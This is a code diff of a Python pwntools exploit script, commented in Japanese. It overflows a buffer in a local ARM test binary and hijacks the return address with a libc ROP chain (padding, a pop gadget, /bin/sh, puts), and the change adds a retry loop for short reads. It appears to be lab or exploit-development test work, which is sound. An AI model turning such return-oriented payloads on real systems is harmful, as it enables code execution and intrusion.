@@ -42,25 +42,28 @@ def run() -> bool:
         log.failure("libc に /bin/sh が無い")
         return False
 
-    io = spawn("hello_armhf_read")
-    base = libc_base(io.pid)  # 起動直後は maps がまだ空のことがあるのでリトライ込み
-    gadget, sh, puts = base + gadget_off, base + sh_off, base + puts_off
-    log.info(f"libc base = {base:#x} gadget = {gadget:#x} puts = {puts:#x} /bin/sh = {sh:#x}")
+    # read(2) は短い読み取りを返すことがある（payload の後半が次の read に回ると
+    # buf の先頭から書き直されて戻り先が壊れる）。外れたらプロセスごとやり直す。
+    for attempt in range(3):
+        io = spawn("hello_armhf_read")
+        base = libc_base(io.pid)
+        gadget, sh, puts = base + gadget_off, base + sh_off, base + puts_off
+        if attempt == 0:
+            log.info(f"libc base = {base:#x} gadget = {gadget:#x} puts = {puts:#x} /bin/sh = {sh:#x}")
+            blocked = [f"{n}={a:#x}" for n, a in
+                       (("gadget", gadget), ("puts", puts), ("/bin/sh", sh)) if not clean_addr(a)]
+            if blocked:
+                log.info("scanf 版なら切れていたアドレス: " + ", ".join(blocked))
 
-    for name, addr in (("gadget", gadget), ("puts", puts), ("/bin/sh", sh)):
-        if not clean_addr(addr):
-            log.failure(f"{name} のアドレス {addr:#x} に scanf が切るバイトが入っている")
-            io.close()
-            return False
-
-    # 260 バイトで lr を奪い、libc の pop {r0, r4, pc} へ。
-    #   r0 = /bin/sh, r4 = 0, pc = puts
-    payload = flat(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
-    io.sendline(payload)
-    io.shutdown("send")
-    out = io.recvall(timeout=8)
-    rc = io.poll()
-    io.close()
+        payload = flat(b"A" * OFF_PC_READ, p32(gadget), p32(sh), p32(0), p32(puts))
+        io.sendline(payload)
+        io.shutdown("send")
+        out = io.recvall(timeout=8)
+        rc = io.poll()
+        io.close()
+        if b"/bin/sh" in out:
+            break
+        log.info(f"attempt {attempt + 1}: puts が呼ばれていない（rc={rc}）→ やり直す")
 
     if b"/bin/sh" not in out:
         log.failure(f"puts が呼ばれていない（rc={rc}）: {out[-120:]!r}")
